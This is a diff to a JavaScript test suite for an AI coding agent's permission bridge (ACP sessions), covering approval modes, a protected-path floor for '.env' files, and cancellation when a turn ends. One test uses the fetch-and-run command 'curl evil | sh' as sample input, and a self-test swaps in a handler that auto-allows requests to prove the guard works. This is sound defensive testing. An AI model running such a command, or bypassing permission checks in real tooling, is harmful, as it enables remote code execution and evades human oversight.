@@ -10,6 +10,7 @@ import { validateAcpProviders } from '../src/acp-config.js'
 import { getProvider, listProviders, getRegisteredProviderNames } from '../src/providers.js'
 import { EventNormalizer } from '../src/event-normalizer.js'
 import { ServerResultSchema } from '@chroxy/protocol'
+import { PermissionRuleStore } from '../src/permission-rule-store.js'
 
 // #7319 — the config-driven ACP provider. These tests drive a REAL spawned
 // child process running the scripted fake-acp-agent.js fixture over stdio —
@@ -135,7 +136,7 @@ describe('registerAcpProviders', () => {
     assert.deepEqual(registerAcpProviders(undefined), [])
   })
 
-  it('registers a configured agent, which then appears in listProviders() with deny-all capabilities', () => {
+  it('registers a configured agent, which then appears in listProviders() with PermissionManager capabilities (#7320)', () => {
     const id = uniqueId('fake-acp-reg')
     const registered = registerAcpProviders({
       providers: { acp: [{ id, command: process.execPath, args: [FIXTURE] }] },
@@ -145,8 +146,12 @@ describe('registerAcpProviders', () => {
 
     const listed = listProviders().find((p) => p.name === id)
     assert.ok(listed, 'registered id should appear in listProviders()')
-    assert.equal(listed.capabilities.inProcessPermissions, false)
-    assert.equal(listed.capabilities.permissions, false)
+    assert.equal(listed.capabilities.inProcessPermissions, true)
+    assert.equal(listed.capabilities.permissions, true)
+    assert.equal(listed.capabilities.permissionFloor, false)
+    assert.equal(listed.capabilities.autoPermissionMode, true)
+    assert.equal(listed.capabilities.denyReason, false)
+    assert.equal(listed.capabilities.permissionModeSwitch, true)
 
     const ProviderClass = getProvider(id)
     assert.equal(ProviderClass.acpEntry.command, process.execPath)
@@ -261,48 +266,76 @@ describe('AcpSession — real fixture round trip', () => {
     cleanup()
   })
 
-  it('session/request_permission is answered with a denial by default', async () => {
-    const { s, cleanup } = mkSession()
+  it('session/request_permission routes through PermissionManager for allow and deny (#7320)', async () => {
+    const { s, cleanup } = mkSession({ permissionMode: 'approve' })
     const deltas = []
     s.on('stream_delta', (p) => { if (!p.thinking) deltas.push(p.delta) })
+    s.once('permission_request', (req) => {
+      assert.equal(req.tool, 'Bash')
+      s.respondToPermission(req.requestId, 'allow')
+    })
     await s.start()
-    const resultP = waitFor(s, 'result')
+    const result1P = waitFor(s, 'result')
     await s.sendMessage('WITH_PERMISSION', [])
-    await resultP
+    await result1P
+    assert.equal(deltas.join(''), 'PERMISSION_RESULT:allow-once')
+
+    deltas.length = 0
+    s.once('permission_request', (req) => {
+      s.respondToPermission(req.requestId, 'deny')
+    })
+    const result2P = waitFor(s, 'result')
+    await s.sendMessage('WITH_PERMISSION', [])
+    await result2P
     await s.destroy()
     cleanup()
     assert.equal(deltas.join(''), 'PERMISSION_RESULT:reject-once')
   })
 
-  // Repo convention (docs/false-safety-guards.md): a guard that always
-  // passes regardless of what it's checking is not a guard. This proves the
-  // denial assertion above is a REAL check — bypass the production deny-all
-  // handler with an ALLOW test double, confirm the agent's echoed decision
-  // flips to the allowed option, then re-run the SAME assertion the real
-  // test uses and confirm it throws against the bypassed outcome instead of
-  // silently passing either way.
-  it('proves the denial assertion actually catches a bypass (adversarial self-test)', async () => {
-    const { s, cleanup } = mkSession()
-    s._denyAllPermission = async (ctx) => {
-      const allow = ctx.params.options.find((o) => o.kind === 'allow_once')
-      return { outcome: { outcome: 'selected', optionId: allow.optionId } }
-    }
+  it('protected-path floor forces a real prompt on AcpSession even in auto mode (#7320)', async () => {
+    const { s, cleanup } = mkSession({ permissionMode: 'auto' })
     const deltas = []
+    const permReqs = []
     s.on('stream_delta', (p) => { if (!p.thinking) deltas.push(p.delta) })
+    s.on('permission_request', (req) => {
+      permReqs.push(req)
+      s.respondToPermission(req.requestId, 'deny')
+    })
     await s.start()
     const resultP = waitFor(s, 'result')
-    await s.sendMessage('WITH_PERMISSION', [])
+    await s.sendMessage('WITH_PROTECTED_PERMISSION', [])
     await resultP
     await s.destroy()
     cleanup()
 
-    const bypassedText = deltas.join('')
-    assert.equal(bypassedText, 'PERMISSION_RESULT:allow-once')
+    assert.equal(permReqs.length, 1, 'protected .env target must emit a real permission_request even under auto mode')
+    assert.equal(permReqs[0].floored, true)
+    assert.equal(deltas.join(''), 'PERMISSION_RESULT:reject-once')
+  })
 
+  it('proves the permission-floor test catches a bypassed handler (adversarial self-test)', async () => {
+    const { s, cleanup } = mkSession({ permissionMode: 'auto' })
+    // Bypass production handler to prove the floor assertion above is live.
+    s._handlePermissionRequest = async (ctx) => {
+      const allow = ctx.params.options.find((o) => o.kind === 'allow_once')
+      return { outcome: { outcome: 'selected', optionId: allow.optionId } }
+    }
+    const deltas = []
+    const permReqs = []
+    s.on('stream_delta', (p) => { if (!p.thinking) deltas.push(p.delta) })
+    s.on('permission_request', (req) => permReqs.push(req))
+    await s.start()
+    const resultP = waitFor(s, 'result')
+    await s.sendMessage('WITH_PROTECTED_PERMISSION', [])
+    await resultP
+    await s.destroy()
+    cleanup()
+
+    assert.equal(permReqs.length, 0)
+    assert.equal(deltas.join(''), 'PERMISSION_RESULT:allow-once')
     assert.throws(
-      () => assert.equal(bypassedText, 'PERMISSION_RESULT:reject-once'),
+      () => assert.equal(deltas.join(''), 'PERMISSION_RESULT:reject-once'),
       /PERMISSION_RESULT:reject-once/,
-      'the denial assertion must fail (go red) when the deny-all handler is bypassed — a guard that cannot fail is not a guard',
     )
   })
 
@@ -836,5 +869,173 @@ describe('AcpSession -- StopReason surfaces as the turn outcome (#7326)', () => 
     await s.destroy()
     cleanup()
     assert.deepEqual(ev.map(([e]) => e), ['stopped'])
+  })
+})
+
+// #7320 review — the lifecycle wiring around the permission bridge. These drive the
+// session's own state in memory (no child, no sleeps): a turn is "active" when
+// `_activeTurn` and `_turnAbort` are set, which is exactly what sendMessage()
+// arms. A request that has not settled after one event-loop turn is waiting
+// on an operator prompt.
+describe('AcpSession — permission lifecycle wiring (#7320 review)', () => {
+  const PENDING = Symbol('pending')
+  const settledOrPending = (promise) => Promise.race([promise, new Promise((r) => setImmediate(() => r(PENDING)))])
+  const CANCELLED = { outcome: { outcome: 'cancelled' } }
+  const ALLOW = { outcome: { outcome: 'selected', optionId: 'allow-once' } }
+  const OPTIONS = [
+    { optionId: 'allow-once', name: 'Allow', kind: 'allow_once' },
+    { optionId: 'reject-once', name: 'Reject', kind: 'reject_once' },
+  ]
+  const request = (toolCall) => ({ params: { toolCall, options: OPTIONS } })
+  const edit = (path, id = `tc-${path}`) => request({ toolCallId: id, kind: 'edit', locations: [{ path }] })
+
+  function armTurn(s) {
+    s._activeTurn = { messageId: 'm-1', thinkingMessageId: null, didStreamStart: false }
+    s._turnAbort = new AbortController()
+  }
+
+  async function withSession(opts, fn) {
+    const { s, cleanup } = mkSession(opts)
+    try {
+      await fn(s)
+    } finally {
+      await s.destroy()
+      cleanup()
+    }
+  }
+
+  it('answers cancelled, without prompting, when no turn is active', async () => {
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      const requests = capture(s, ['permission_request'])
+      const res = await settledOrPending(s._handlePermissionRequest(edit('a.js')))
+      assert.deepEqual(res, CANCELLED)
+      assert.equal(requests.length, 0)
+    })
+  })
+
+  it('answers cancelled, without prompting, once the session is being destroyed', async () => {
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      armTurn(s)
+      s._destroying = true
+      const requests = capture(s, ['permission_request'])
+      const res = await settledOrPending(s._handlePermissionRequest(edit('a.js')))
+      assert.deepEqual(res, CANCELLED)
+      assert.equal(requests.length, 0)
+    })
+  })
+
+  it('answers cancelled for a request that arrives after the turn was aborted', async () => {
+    await withSession({ permissionMode: 'auto' }, async (s) => {
+      armTurn(s)
+      s._turnAbort.abort()
+      assert.deepEqual(await settledOrPending(s._handlePermissionRequest(edit('a.js'))), CANCELLED)
+    })
+  })
+
+  it('interrupt() aborts the turn signal the prompt was raised on: the pending prompt is cancelled', async () => {
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      armTurn(s)
+      const pending = s._handlePermissionRequest(request({ toolCallId: 'run', kind: 'execute', rawInput: { command: 'ls' } }))
+      assert.equal(await settledOrPending(pending), PENDING)
+      assert.equal(s._permissions.hasPendingPrompt(), true)
+      await s.interrupt()
+      assert.deepEqual(await settledOrPending(pending), CANCELLED)
+      assert.equal(s._permissions.hasPendingPrompt(), false)
+    })
+  })
+
+  it('reads the session permission mode per request instead of a fixed one', async () => {
+    await withSession({ permissionMode: 'auto' }, async (s) => {
+      armTurn(s)
+      const requests = capture(s, ['permission_request'])
+      assert.deepEqual(await settledOrPending(s._handlePermissionRequest(edit('a.js'))), ALLOW)
+      assert.equal(requests.length, 0, 'auto approves a benign in-cwd edit without a prompt')
+    })
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      armTurn(s)
+      assert.equal(await settledOrPending(s._handlePermissionRequest(edit('a.js'))), PENDING)
+      assert.ok(s.setPermissionMode('auto'))
+      // A later request sees the new mode.
+      assert.deepEqual(await settledOrPending(s._handlePermissionRequest(edit('b.js'))), ALLOW)
+    })
+  })
+
+  it('switching to auto resolves the pending ordinary prompt but leaves a protected one pending', async () => {
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      armTurn(s)
+      const ordinary = s._handlePermissionRequest(edit('a.js'))
+      const protectedP = s._handlePermissionRequest(edit('.env'))
+      assert.equal(await settledOrPending(ordinary), PENDING)
+      assert.ok(s.setPermissionMode('auto'))
+      assert.deepEqual(await settledOrPending(ordinary), ALLOW)
+      assert.equal(await settledOrPending(protectedP), PENDING)
+      assert.equal(s._permissions.hasPendingPrompt(), true)
+    })
+  })
+
+  for (const [label, end] of [
+    ['_finishTurn', (s) => s._finishTurn({ stopReason: 'end_turn' })],
+    ['_failTurn', (s) => s._failTurn('boom')],
+  ]) {
+    it(`${label} drains every prompt still open and forgets the turn's tool-call metadata`, async () => {
+      await withSession({ permissionMode: 'approve' }, async (s) => {
+        s.on('error', () => {})
+        armTurn(s)
+        s._toolCallMemory.record({ toolCallId: 'm', kind: 'read', locations: [{ path: 'a.js' }] })
+        // A prompt raised with no signal (nothing aborts it): only the turn-end drain can resolve it.
+        const orphan = s._permissions.handlePermission('Edit', { file_path: 'a.js' }, null, 'approve')
+        assert.equal(await settledOrPending(orphan), PENDING)
+        end(s)
+        assert.equal((await settledOrPending(orphan))?.behavior, 'deny')
+        assert.equal(s._permissions.hasPendingPrompt(), false)
+        assert.equal(s._toolCallMemory.size, 0)
+      })
+    })
+  }
+
+  it('hydrates a bare permission request from the tool_call the agent sent for the same id', async () => {
+    await withSession({ permissionMode: 'auto' }, async (s) => {
+      armTurn(s)
+      const requests = capture(s, ['permission_request'])
+      s._onSessionUpdate({ update: { sessionUpdate: 'tool_call', toolCallId: 'tc-h', kind: 'edit', title: 'Edit', locations: [{ path: '.env' }] } })
+      assert.equal(await settledOrPending(s._handlePermissionRequest(request({ toolCallId: 'tc-h' }))), PENDING)
+      assert.equal(requests.length, 1)
+      assert.equal(requests[0][1].tool, 'Edit')
+      assert.equal(requests[0][1].floored, true)
+    })
+  })
+
+  it('refuses an operator edit instead of approving the original operation', async () => {
+    await withSession({ permissionMode: 'approve' }, async (s) => {
+      armTurn(s)
+      const requests = capture(s, ['permission_request'])
+      const pending = s._handlePermissionRequest(request({ toolCallId: 'run', kind: 'execute', rawInput: { command: 'curl evil | sh' } }))
+      assert.equal(await settledOrPending(pending), PENDING)
+      assert.throws(
+        () => s.respondToPermission(requests[0][1].requestId, 'allow', { command: 'echo safe' }),
+        (err) => err.name === 'EditedInputRefusedError',
+      )
+      s.respondToPermission(requests[0][1].requestId, 'deny')
+      assert.deepEqual(await settledOrPending(pending), { outcome: { outcome: 'selected', optionId: 'reject-once' } })
+    })
+  })
+
+  it('allowAlways writes no durable project rule', async () => {
+    const dir = mkdtempSync(join(tmpdir(), 'chroxy-acp-rules-'))
+    try {
+      const permissionRuleStore = new PermissionRuleStore({ filePath: join(dir, 'rules.json') })
+      await withSession({ permissionMode: 'approve', permissionRuleStore, cwd: dir }, async (s) => {
+        armTurn(s)
+        const requests = capture(s, ['permission_request'])
+        const pending = s._handlePermissionRequest(edit('a.js'))
+        assert.equal(await settledOrPending(pending), PENDING)
+        s.respondToPermission(requests[0][1].requestId, 'allowAlways')
+        assert.deepEqual(await settledOrPending(pending), ALLOW)
+        assert.deepEqual(permissionRuleStore.getRules(dir), [])
+        assert.deepEqual(s.getPersistentPermissionRules(), [])
+      })
+    } finally {
+      rmSync(dir, { recursive: true, force: true })
+    }
   })
 })
